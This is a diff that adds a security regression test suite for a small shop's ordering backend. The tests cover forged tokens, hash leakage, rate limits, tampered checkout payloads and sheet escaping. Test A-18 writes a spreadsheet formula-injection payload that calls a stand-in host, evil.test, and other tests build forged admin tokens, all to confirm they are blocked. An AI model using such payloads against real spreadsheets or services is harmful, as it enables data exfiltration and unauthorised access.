@@ -1,0 +1,547 @@
+import { describe, it } from "node:test";
+import assert from "node:assert/strict";
+import crypto from "node:crypto";
+import fs from "node:fs";
+import path from "node:path";
+import { fileURLToPath } from "node:url";
+
+import { createGasEnv } from "./gas-harness.mjs";
+import { parseMenuToProductRows, serializeProductsCsv } from "../../scripts/generate-products-csv.mjs";
+
+const __dirname = path.dirname(fileURLToPath(import.meta.url));
+const MENU_PATH = path.resolve(__dirname, "../../data/lessfilemenu.txt");
+
+function setupReadyEnv() {
+  const env = createGasEnv();
+  env.sandbox.setupInitialAdmin("owner@example.test", "OwnerPass123!", "Pemilik Uji");
+  const login = env.callApi("/auth/login", "POST", {
+    email: "owner@example.test",
+    password: "OwnerPass123!",
+  });
+  assert.equal(login.ok, true);
+  assert.equal(login.code, 200);
+
+  // Seed 2 products: Chicken Burger (upgrade eligible) & Ekonomis (non-eligible)
+  const p1 = env.callApi(
+    "/admin/products",
+    "POST",
+    {
+      code: "0047",
+      name: "Brown Melt Burger",
+      category: "CHICKEN BURGER BY LESSFILLE",
+      variant: "Regular",
+      price: 26000,
+      stock: 5,
+      status: "Aktif",
+    },
+    login.token
+  );
+  assert.equal(p1.ok, true);
+
+  const p2 = env.callApi(
+    "/admin/products",
+    "POST",
+    {
+      code: "0005",
+      name: "Original",
+      category: "LESSFILLE EKONOMIS",
+      variant: "Regular",
+      price: 20000,
+      stock: 3,
+      status: "Aktif",
+    },
+    login.token
+  );
+  assert.equal(p2.ok, true);
+
+  return { env, adminToken: login.token };
+}
+
+describe("Phase 1 Backend Hardening — Checklist A", () => {
+  it("A-10: No auto-seed admin on fresh spreadsheet; setupInitialAdmin works once and rejects second call", () => {
+    const env = createGasEnv();
+    const pub = env.callApi("/settings", "GET");
+    assert.equal(pub.ok, true);
+    // AdminAuth must remain empty
+    const adminRows = env.sandbox.readRows(env.sandbox.SpreadsheetApp.getActiveSpreadsheet(), "AdminAuth");
+    assert.equal(adminRows.length, 0);
+
+    const created = env.sandbox.setupInitialAdmin("owner@example.test", "StrongPass99", "Owner");
+    assert.equal(created.ok, true);
+    assert.equal(created.role, "owner");
+
+    assert.throws(() => {
+      env.sandbox.setupInitialAdmin("other@example.test", "StrongPass99", "Other");
+    });
+  });
+
+  it("A-01 & A-02: Forged lf_ admin token and lfu_ member token are rejected with 401", () => {
+    const { env } = setupReadyEnv();
+    const forgedAdmin = "lf_" + Buffer.from(`owner@example.test:${Date.now()}`).toString("base64").replace(/=+$/, "");
+    for (const [ep, method, body] of [
+      ["/admin/products", "GET", {}],
+      ["/users", "GET", {}],
+      ["/backup", "GET", {}],
+      ["/settings", "PUT", { store_name: "Hacked" }],
+    ]) {
+      const res = env.callApi(ep, method, body, forgedAdmin);
+      assert.equal(res.ok, false);
+      assert.equal(res.code, 401, `${method} ${ep} must reject forged lf_ token`);
+    }
+
+    const forgedMember = "lfu_" + Buffer.from(`member@example.test:${Date.now()}`).toString("base64url");
+    assert.equal(env.callApi("/auth/user/profile", "GET", {}, forgedMember).code, 401);
+    assert.equal(env.callApi("/transactions/my", "GET", {}, forgedMember).code, 401);
+  });
+
+  it("A-03 & A-08: POST /users removed (404); register enforces >=8 chars & uniqueness; PUT profile binds session email", () => {
+    const { env } = setupReadyEnv();
+    assert.equal(env.callApi("/users", "POST", { name: "Hacker", email: "x@example.test" }).code, 404);
+
+    // Password < 8 rejected
+    const shortPw = env.callApi("/auth/user/register", "POST", {
+      name: "Member Satu",
+      username: "member1",
+      email: "m1@example.test",
+      password: "short77",
+    });
+    assert.equal(shortPw.code, 400);
+
+    const regA = env.callApi("/auth/user/register", "POST", {
+      name: "Member Satu",
+      username: "member1",
+      email: "m1@example.test",
+      password: "Password1!",
+    });
+    assert.equal(regA.code, 200);
+    assert.ok(regA.token.startsWith("lfs_"));
+
+    const regB = env.callApi("/auth/user/register", "POST", {
+      name: "Member Dua",
+      username: "member2",
+      email: "m2@example.test",
+      password: "Password2!",
+    });
+    assert.equal(regB.code, 200);
+
+    // Duplicate email rejected with 409 without overwriting
+    const dup = env.callApi("/auth/user/register", "POST", {
+      name: "Impostor",
+      username: "impostor",
+      email: "m1@example.test",
+      password: "NewPassword9!",
+    });
+    assert.equal(dup.code, 409);
+
+    // PUT /auth/user/profile without token -> 401
+    assert.equal(env.callApi("/auth/user/profile", "PUT", { name: "Anon" }).code, 401);
+
+    // Member A attempts to modify Member B by passing email: m2@example.test
+    const upd = env.callApi(
+      "/auth/user/profile",
+      "PUT",
+      { email: "m2@example.test", name: "Member Satu Edited" },
+      regA.token
+    );
+    assert.equal(upd.code, 200);
+    assert.equal(upd.user.email, "m1@example.test");
+    assert.equal(upd.user.name, "Member Satu Edited");
+
+    // Verify Member B untouched
+    const profB = env.callApi("/auth/user/profile", "GET", {}, regB.token);
+    assert.equal(profB.user.name, "Member Dua");
+  });
+
+  it("A-04 & A-05: GET /transactions requires admin; /transactions/my scopes to member; lookup generic 404 + rate limit", () => {
+    const { env, adminToken } = setupReadyEnv();
+    assert.equal(env.callApi("/transactions", "GET").code, 401);
+
+    const regA = env.callApi("/auth/user/register", "POST", {
+      name: "Member A",
+      username: "mema",
+      email: "a@example.test",
+      password: "PasswordA1",
+    });
+    const regB = env.callApi("/auth/user/register", "POST", {
+      name: "Member B",
+      username: "memb",
+      email: "b@example.test",
+      password: "PasswordB1",
+    });
+
+    const txA = env.callApi(
+      "/transactions",
+      "POST",
+      {
+        items: [{ code: "0047", qty: 1 }],
+        customer: { name: "Member A", phone: "081234567890", email: "a@example.test" },
+      },
+      regA.token
+    );
+    assert.equal(txA.code, 200);
+
+    const txB = env.callApi(
+      "/transactions",
+      "POST",
+      {
+        items: [{ code: "0005", qty: 1 }],
+        customer: { name: "Member B", phone: "081299998888", email: "b@example.test" },
+      },
+      regB.token
+    );
+    assert.equal(txB.code, 200);
+
+    const myA = env.callApi("/transactions/my", "GET", {}, regA.token);
+    assert.equal(myA.code, 200);
+    assert.equal(myA.items.length, 1);
+    assert.equal(myA.items[0].id, txA.item.id);
+
+    // Admin sees both
+    const allAdmin = env.callApi("/transactions", "GET", {}, adminToken);
+    assert.equal(allAdmin.code, 200);
+    assert.equal(allAdmin.items.length, 2);
+
+    // Lookup with right contact succeeds; wrong contact -> generic 404
+    const hit = env.callApi("/transactions/lookup", "POST", { id: txA.item.id, contact: "081234567890" });
+    assert.equal(hit.code, 200);
+    assert.equal(hit.item.id, txA.item.id);
+
+    const miss = env.callApi("/transactions/lookup", "POST", { id: txA.item.id, contact: "081111111111" });
+    assert.equal(miss.code, 404);
+    assert.equal(miss.error, "Pesanan tidak ditemukan");
+
+    // Rate limit lookup after 10 attempts per contact
+    for (let i = 0; i < 9; i++) {
+      env.callApi("/transactions/lookup", "POST", { id: "TX-NOPE", contact: "081111111111" });
+    }
+    const rl = env.callApi("/transactions/lookup", "POST", { id: txA.item.id, contact: "081111111111" });
+    assert.equal(rl.code, 429);
+  });
+
+  it("A-06: GET /announcements filters by server and strips target_emails & created_by", () => {
+    const { env, adminToken } = setupReadyEnv();
+    const regA = env.callApi("/auth/user/register", "POST", {
+      name: "Alice",
+      username: "alice",
+      email: "alice@example.test",
+      password: "PasswordA1",
+    });
+    const regB = env.callApi("/auth/user/register", "POST", {
+      name: "Bob",
+      username: "bob",
+      email: "bob@example.test",
+      password: "PasswordB1",
+    });
+
+    const pubAnn = env.callApi(
+      "/announcements",
+      "POST",
+      {
+        title: "Promo Umum",
+        message: "Diskon 3K",
+        category: "promo",
+        audience: "all",
+        voucher_code: "UMUM3K",
+        discount_type: "fixed",
+        discount_value: 3000,
+        min_order: 10000,
+        active: true,
+      },
+      adminToken
+    );
+    assert.equal(pubAnn.code, 200);
+
+    // Unauthenticated sees only Promo Umum, no target_emails/created_by, no WELCOME5K
+    const guestRes = env.callApi("/announcements", "GET");
+    assert.equal(guestRes.code, 200);
+    assert.equal(guestRes.items.length, 1);
+    assert.equal(guestRes.items[0].voucher.code, "UMUM3K");
+    assert.equal("target_emails" in guestRes.items[0], false);
+    assert.equal("created_by" in guestRes.items[0], false);
+
+    // Alice sees Promo Umum + her own WELCOME5K (not Bob's)
+    const aliceRes = env.callApi("/announcements", "GET", {}, regA.token);
+    assert.equal(aliceRes.items.length, 2);
+    for (const a of aliceRes.items) {
+      assert.equal("target_emails" in a, false);
+      assert.equal("created_by" in a, false);
+    }
+
+    // Bob sees Promo Umum + Bob's WELCOME5K (not Alice's)
+    const bobRes = env.callApi("/announcements", "GET", {}, regB.token);
+    assert.equal(bobRes.items.length, 2);
+    assert.ok(bobRes.items.some((a) => a.title.includes("@bob")));
+    assert.ok(!bobRes.items.some((a) => a.title.includes("@alice")));
+  });
+
+  it("A-07: Zero password_hash leakage across all responses; /backup owner-only", () => {
+    const { env, adminToken } = setupReadyEnv();
+    const reg = env.callApi("/auth/user/register", "POST", {
+      name: "User LeakCheck",
+      username: "leakcheck",
+      email: "leak@example.test",
+      password: "PasswordL1",
+    });
+
+    // Add a staff admin directly to test owner-only RBAC
+    const ss = env.sandbox.SpreadsheetApp.getActiveSpreadsheet();
+    const admins = env.sandbox.readRows(ss, "AdminAuth");
+    admins.push({
+      id: "ADM-002",
+      email: "staff@example.test",
+      name: "Staff Uji",
+      password_hash: env.sandbox.hashPassword("StaffPass1!"),
+      role: "staff",
+      updated_at: new Date().toISOString(),
+    });
+    env.sandbox.writeAllRows(ss, "AdminAuth", admins);
+    const staffLogin = env.callApi("/auth/login", "POST", {
+      email: "staff@example.test",
+      password: "StaffPass1!",
+    });
+    assert.equal(staffLogin.code, 200);
+    assert.equal(env.callApi("/backup", "GET", {}, staffLogin.token).code, 403);
+
+    const responses = [
+      reg,
+      env.callApi("/users", "GET", {}, adminToken),
+      env.callApi("/users/" + reg.user.id, "PUT", { name: "Updated LeakCheck" }, adminToken),
+      env.callApi("/auth/profile", "PUT", { name: "Pemilik Baru" }, adminToken),
+      env.callApi("/backup", "GET", {}, adminToken),
+    ];
+    for (const r of responses) {
+      assert.equal(r.code, 200);
+      const raw = JSON.stringify(r);
+      assert.equal(raw.includes("password_hash"), false, "Response leaked password_hash");
+      assert.equal(raw.includes("sha256$"), false, "Response leaked salted hash");
+      assert.equal(raw.includes("pbkdf2_sha256$"), false, "Response leaked PBKDF2 hash");
+    }
+  });
+
+  it("A-09: Salted PBKDF2 hash format & transparent legacy 64-hex migration on login", () => {
+    const { env } = setupReadyEnv();
+    const ss = env.sandbox.SpreadsheetApp.getActiveSpreadsheet();
+    const admins = env.sandbox.readRows(ss, "AdminAuth");
+    assert.ok(String(admins[0].password_hash).startsWith("pbkdf2_sha256$"));
+
+    // Insert legacy unsalted SHA-256 admin
+    const legacyHash = crypto.createHash("sha256").update("LegacyPass1!").digest("hex");
+    admins.push({
+      id: "ADM-LEG",
+      email: "legacy@example.test",
+      name: "Legacy Admin",
+      password_hash: legacyHash,
+      role: "staff",
+      updated_at: new Date().toISOString(),
+    });
+    env.sandbox.writeAllRows(ss, "AdminAuth", admins);
+
+    const login = env.callApi("/auth/login", "POST", {
+      email: "legacy@example.test",
+      password: "LegacyPass1!",
+    });
+    assert.equal(login.code, 200);
+
+    const after = env.sandbox.readRows(ss, "AdminAuth").find((a) => a.email === "legacy@example.test");
+    assert.ok(String(after.password_hash).startsWith("pbkdf2_sha256$"), "Legacy hash must be rehashed to PBKDF2 on login");
+  });
+
+  it("A-11 & A-12: Login rate-limit (5 fails -> 429), session TTL, logout audit before revoke", () => {
+    const { env, adminToken } = setupReadyEnv();
+
+    // 5 failed logins -> 6th blocked 429 even with correct password
+    for (let i = 0; i < 5; i++) {
+      const bad = env.callApi("/auth/login", "POST", { email: "owner@example.test", password: "WrongPassword" });
+      assert.equal(bad.code, 401);
+    }
+    const blocked = env.callApi("/auth/login", "POST", { email: "owner@example.test", password: "OwnerPass123!" });
+    assert.equal(blocked.code, 429);
+
+    // Existing valid token works, then logout writes audit and revokes immediately
+    assert.equal(env.callApi("/auth/session", "GET", {}, adminToken).code, 200);
+    const out = env.callApi("/auth/logout", "POST", {}, adminToken);
+    assert.equal(out.code, 200);
+    assert.equal(env.callApi("/auth/session", "GET", {}, adminToken).code, 401);
+
+    const auditRows = env.sandbox.readRows(env.sandbox.SpreadsheetApp.getActiveSpreadsheet(), "AuditLog");
+    assert.equal(auditRows[0].action, "LOGOUT");
+  });
+
+  it("A-13, A-14, A-15: Server-authoritative checkout, code normalization, upgrade rules, vouchers, stock & idempotency", () => {
+    const { env, adminToken } = setupReadyEnv();
+    const reg = env.callApi("/auth/user/register", "POST", {
+      name: "Pembeli",
+      username: "pembeli",
+      email: "buyer@example.test",
+      password: "BuyerPass1!",
+    });
+
+    // Reject upgrade on non-eligible category (0005 Ekonomis)
+    const badUpg = env.callApi("/transactions", "POST", {
+      items: [{ code: "5", qty: 1, upgrade: true }],
+      customer: { name: "Pembeli", phone: "081234567890" },
+    });
+    assert.equal(badUpg.code, 400);
+
+    // Reject unknown code
+    const badCode = env.callApi("/transactions", "POST", {
+      items: [{ code: "9999", qty: 1 }],
+      customer: { name: "Pembeli", phone: "081234567890" },
+    });
+    assert.equal(badCode.code, 400);
+
+    // Reject personal voucher without member token
+    const badVoucher = env.callApi("/transactions", "POST", {
+      items: [{ code: "47", qty: 1 }],
+      voucher_code: "WELCOME5K",
+      customer: { name: "Tamu", phone: "081234567890" },
+    });
+    assert.equal(badVoucher.code, 403);
+
+    // Tampered payload: amount=1, discount_idr=999999, type=OUT, status=Selesai, unpadded code "47" + upgrade + WELCOME5K
+    const clientOrderId = "order-uuid-12345";
+    const order = env.callApi(
+      "/transactions",
+      "POST",
+      {
+        items: [{ code: "47", qty: 2, upgrade: true }],
+        voucher_code: "WELCOME5K",
+        amount: 1,
+        discount_idr: 999999,
+        type: "OUT",
+        status: "Selesai",
+        timestamp: "2000-01-01T00:00:00Z",
+        customer: { name: "Pembeli", phone: "081234567890" },
+        client_order_id: clientOrderId,
+      },
+      reg.token
+    );
+    assert.equal(order.code, 200);
+    // (26000 + 4000) * 2 = 60000 - 5000 = 55000
+    assert.equal(order.item.subtotal, 60000);
+    assert.equal(order.item.discount_idr, 5000);
+    assert.equal(order.item.amount, 55000);
+    assert.equal(order.item.type, "IN");
+    assert.equal(order.item.status, "Proses");
+    assert.equal(order.item.items[0].code, "0047");
+
+    // Idempotent retry returns same transaction without decrementing stock again
+    const retry = env.callApi(
+      "/transactions",
+      "POST",
+      {
+        items: [{ code: "47", qty: 2, upgrade: true }],
+        voucher_code: "WELCOME5K",
+        customer: { name: "Pembeli", phone: "081234567890" },
+        client_order_id: clientOrderId,
+      },
+      reg.token
+    );
+    assert.equal(retry.code, 200);
+    assert.equal(retry.item.id, order.item.id);
+
+    const prods = env.callApi("/admin/products", "GET", {}, adminToken);
+    const p47 = prods.items.find((p) => p.code === "0047");
+    assert.equal(p47.stock, 3); // started at 5, decremented once by 2
+
+    // Qty > stock -> 409 OUT_OF_STOCK
+    const oos = env.callApi("/transactions", "POST", {
+      items: [{ code: "0047", qty: 4 }],
+      customer: { name: "Pembeli", phone: "081234567890" },
+    });
+    assert.equal(oos.code, 409);
+    assert.equal(oos.meta.code, "OUT_OF_STOCK");
+  });
+
+  it("A-16 & A-17: Lock contention returns 503; maintenance mode rejects checkout with 503", () => {
+    const { env, adminToken } = setupReadyEnv();
+    env.setLockFail(true);
+    const busy = env.callApi("/transactions", "POST", {
+      items: [{ code: "0047", qty: 1 }],
+      customer: { name: "Pembeli", phone: "081234567890" },
+    });
+    assert.equal(busy.code, 503);
+    env.setLockFail(false);
+
+    env.callApi("/settings", "PUT", { maintenance_mode: "true", maintenance_message: "Tutup sebentar" }, adminToken);
+    const maint = env.callApi("/transactions", "POST", {
+      items: [{ code: "0047", qty: 1 }],
+      customer: { name: "Pembeli", phone: "081234567890" },
+    });
+    assert.equal(maint.code, 503);
+    assert.equal(maint.error, "Tutup sebentar");
+  });
+
+  it("A-18: Formula injection payloads are escaped with leading apostrophe on sheet writes", () => {
+    const { env, adminToken } = setupReadyEnv();
+    const res = env.callApi(
+      "/announcements",
+      "POST",
+      {
+        title: "=IMPORTDATA(\"http://evil.test\")",
+        message: "+SUM(1,2)",
+        category: "info",
+        audience: "all",
+        active: true,
+      },
+      adminToken
+    );
+    assert.equal(res.code, 200);
+    const escapedTitle = env.rawWrittenCells.some(
+      (c) => c.sheet === "Announcements" && c.value === "'=IMPORTDATA(\"http://evil.test\")"
+    );
+    const escapedMsg = env.rawWrittenCells.some((c) => c.sheet === "Announcements" && c.value === "'+SUM(1,2)");
+    assert.equal(escapedTitle, true);
+    assert.equal(escapedMsg, true);
+  });
+
+  it("A-19, A-20, A-25: Removed endpoints return 404; status transitions & stock restore once; generic 500 error", () => {
+    const { env, adminToken } = setupReadyEnv();
+    for (const ep of ["/sync/import", "/reset", "/sheets/init", "/audit", "/users"]) {
+      const r = env.callApi(ep, "POST", { confirm: "RESET" }, adminToken);
+      assert.equal(r.code, 404, `POST ${ep} must be removed (404)`);
+    }
+
+    // Order -> Batal restores stock once; final status cannot transition again
+    const tx = env.callApi("/transactions", "POST", {
+      items: [{ code: "0005", qty: 2 }],
+      customer: { name: "Tamu", phone: "081234567890" },
+    });
+    assert.equal(tx.code, 200);
+    assert.equal(env.callApi("/admin/products", "GET", {}, adminToken).items.find((p) => p.code === "0005").stock, 1);
+
+    const cancel = env.callApi("/transactions/" + tx.item.id, "PUT", { status: "Batal" }, adminToken);
+    assert.equal(cancel.code, 200);
+    assert.equal(cancel.item.stock_restored, "true");
+    assert.equal(env.callApi("/admin/products", "GET", {}, adminToken).items.find((p) => p.code === "0005").stock, 3);
+
+    // Illegal transition Batal -> Selesai -> 409
+    assert.equal(env.callApi("/transactions/" + tx.item.id, "PUT", { status: "Selesai" }, adminToken).code, 409);
+
+    // Owner can delete transaction
+    assert.equal(env.callApi("/transactions/" + tx.item.id, "DELETE", {}, adminToken).code, 200);
+
+    // Generic 500 error without leaking internal details
+    env.setThrowOnRead(true);
+    const errRes = env.callApi("/products", "GET");
+    assert.equal(errRes.code, 500);
+    assert.equal(errRes.error, "Terjadi kesalahan pada server");
+    assert.equal(JSON.stringify(errRes).includes("secret_sheet_id_123"), false);
+    assert.equal(env.getLockCount(), 0);
+  });
+
+  it("P1-08: generate-products-csv.mjs parses 46 items across 5 categories with formula-safe CSV", () => {
+    const menuText = fs.readFileSync(MENU_PATH, "utf8");
+    const rows = parseMenuToProductRows(menuText, 50);
+    assert.equal(rows.length, 46);
+    const burger = rows.find((r) => r.code === "0047");
+    assert.equal(burger.name, "Brown Melt Burger");
+    assert.equal(burger.category, "CHICKEN BURGER BY LESSFILLE");
+    assert.equal(burger.price, 26000);
+
+    const csv = serializeProductsCsv([
+      { code: "0099", name: "=EVIL()", category: "TEST", variant: "", price: 1000, stock: 1, status: "Aktif" },
+    ]);
+    assert.ok(csv.includes("'=EVIL()"));
+  });
+});
